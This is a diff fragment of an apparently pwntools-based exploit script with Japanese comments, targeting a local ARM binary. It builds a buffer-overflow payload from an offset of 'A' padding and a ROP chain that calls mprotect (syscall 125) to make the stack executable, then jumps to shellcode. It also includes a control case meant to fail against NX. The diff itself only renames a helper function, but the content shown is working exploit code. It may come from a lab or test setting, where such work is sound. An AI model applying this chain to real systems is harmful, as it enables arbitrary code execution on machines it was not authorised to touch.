@@ -42,21 +42,21 @@ def run() -> bool:
            ("armhf_sp_page", "armhf_pop_r1r2r7", "armhf_svc_continue", "armhf_jump_sp")}
     log.info("ガジェット: " + " ".join(f"{k}={v:#x}" for k, v in sym.items()))
 
-    chain = flat(
+    chain = flat_arch(
         p32(sym["armhf_sp_page"]),
         p32(sym["armhf_pop_r1r2r7"]), p32(LENGTH), p32(PROT), p32(125),
         p32(sym["armhf_svc_continue"]), p32(0), p32(0),
         p32(sym["armhf_jump_sp"]),
         shellcode(),
     )
-    payload = flat(b"A" * OFF_PC, chain)
+    payload = flat_arch(b"A" * OFF_PC, chain)
     if _ws(payload):
         log.failure("ペイロードに scanf が切る空白バイトが入っている")
         return False
 
     # 対照: mprotect を呼ばずに同じシェルコードへ飛ぶ → NX に弾かれるはず
     io = spawn(BIN)
-    io.sendline(flat(b"A" * OFF_PC, p32(sym["armhf_jump_sp"]), shellcode()))
+    io.sendline(flat_arch(b"A" * OFF_PC, p32(sym["armhf_jump_sp"]), shellcode()))
     io.shutdown("send")
     io.recvall(timeout=8)
     rc_nx = io.poll()
